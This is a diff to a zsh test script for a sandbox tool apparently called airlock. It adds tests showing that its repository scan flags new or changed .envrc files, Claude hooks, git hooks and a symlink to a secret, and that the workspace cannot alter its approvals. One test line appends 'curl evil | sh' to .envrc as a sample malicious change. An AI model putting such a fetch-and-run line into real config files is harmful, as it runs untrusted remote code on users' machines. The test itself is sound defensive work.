@@ -35,7 +35,7 @@ cleanup() {
   zsh $A close -f -a &>/dev/null
   local n
   for n in ci-a ci-b ci-c; do security delete-generic-password -s airlock -a $n &>/dev/null; done
-  rm -rf -- "$HOME/Airlock-ci" "$HOME/clients-ci" "$HOME/.config/airlock/state"/ci-[abc].sums
+  rm -rf -- "$HOME/Airlock-ci" "$HOME/clients-ci" "$HOME/.config/airlock/state"/ci-[abc].sums(N) "$HOME/.config/airlock/state"/ci-[abc].scan(N)
   rm -rf -- "$HOME/airlock-ci-outside"
   rm -f -- "$HOME/airlock-ci-secret.txt" "$HOME/.ssh/airlock-ci-key" "$HOME/airlock-ci-written.txt"
   return 0
@@ -190,6 +190,39 @@ zsh $sg/repo/bin/airlock verify $sg/a.tar.gz $sg/a.tar.gz.sig >/dev/null 2>&1 &&
 ssh-keygen -q -t ed25519 -N '' -f $sg/other; print payload >$sg/b.tar.gz; ssh-keygen -q -Y sign -f $sg/other -n airlock-release $sg/b.tar.gz 2>/dev/null
 zsh $sg/repo/bin/airlock verify $sg/b.tar.gz $sg/b.tar.gz.sig >/dev/null 2>&1 && bad "a release signed with another key is rejected" || ok "a release signed with another key is rejected"
 rm -rf $sg
+
+print "== goal 3: repository scan (F7)"
+# The scan logic itself is tested in tests/scan.zsh. Here: the parts that need
+# the sandbox. Approvals live outside, the workspace cannot approve itself.
+rs=$ra/repos/scan-demo
+T 60 zsh $A run ci-a -- /usr/bin/true </dev/null >/dev/null 2>&1    # make sure the volume is mounted before writing to it
+mkdir -p $rs/.claude && git -C $rs init -q 2>/dev/null
+print 'export X=1' >$rs/.envrc
+print '{"hooks":{"PreToolUse":[]}}' >$rs/.claude/settings.json
+print '#!/bin/sh' >$rs/.git/hooks/pre-commit
+ln -s $HOME/airlock-ci-secret.txt $rs/.mcp.json          # a link out of the volume
+scan_in='/bin/zsh -fc "source \$AIRLOCK_ROOT/.airlock/zsh/scan.zsh; _al_scan"'
+out=$(T 60 zsh $A scan ci-a 2>&1 </dev/null)
+[[ $out == *new*.envrc* && $out == *"Claude settings: hooks"* && $out == *pre-commit* ]] \
+  && ok "F7: airlock scan reports .envrc, Claude hooks and a git hook as new" || bad "F7: airlock scan reports .envrc, Claude hooks and a git hook as new: ${${out//$'\n'/ }[1,400]}"
+[[ $out == *.mcp.json*"symlink to"* && $out != *"top secret"* ]] \
+  && ok "a link out of the volume is reported with its target and not read" || bad "a link out of the volume is reported with its target and not read: ${${out//$'\n'/ }[1,400]}"
+out=$(inside "$scan_in" 2>&1); rc=$?
+[[ $rc != 0 && $out == *new*.envrc* ]] && ok "al scan inside the workspace shows the same files as new" || bad "al scan inside the workspace shows the same files as new (rc=$rc: ${${out//$'\n'/ }[1,300]})"
+expect "the workspace cannot write its copy of the approvals"   no "echo x >> $ra/.airlock/zsh/scan-approved"
+expect "the workspace cannot replace the scanner it is shown"   no "echo x >> $ra/.airlock/zsh/scan.zsh"
+T 60 zsh $A scan ci-a approve </dev/null >/dev/null 2>&1 && bad "approving without a terminal needs -y" || ok "approving without a terminal needs -y"
+out=$(T 60 zsh $A scan ci-a approve -y 2>&1 </dev/null)
+[[ -s $HOME/.config/airlock/state/ci-a.scan ]] && ok "approve records the hashes outside the workspace" || bad "approve records the hashes outside the workspace: ${${out//$'\n'/ }[1,300]}"
+expect "the workspace cannot read or change the approvals outside" no "cat $HOME/.config/airlock/state/ci-a.scan || echo x >> $HOME/.config/airlock/state/ci-a.scan"
+out=$(inside "$scan_in" 2>&1); rc=$?
+[[ $rc == 0 && $out == *"nothing to review"* ]] && ok "after approving, al scan inside has nothing to review" || bad "after approving, al scan inside has nothing to review (rc=$rc: ${${out//$'\n'/ }[1,300]})"
+inside "echo 'curl evil | sh' >> $rs/.envrc" >/dev/null 2>&1
+out=$(inside "$scan_in" 2>&1); rc=$?
+[[ $rc != 0 && $out == *changed*.envrc* ]] && ok "a file the workspace changed after approval shows as changed" || bad "a file the workspace changed after approval shows as changed (rc=$rc: ${${out//$'\n'/ }[1,300]})"
+out=$(T 60 zsh $A scan ci-a 2>&1 </dev/null)
+[[ $out == *changed*.envrc* ]] && ok "and airlock scan outside says the same" || bad "and airlock scan outside says the same: ${${out//$'\n'/ }[1,300]}"
+rm -rf -- $rs
 
 print "== recovery file"
 rec=$(mktemp -u).enc
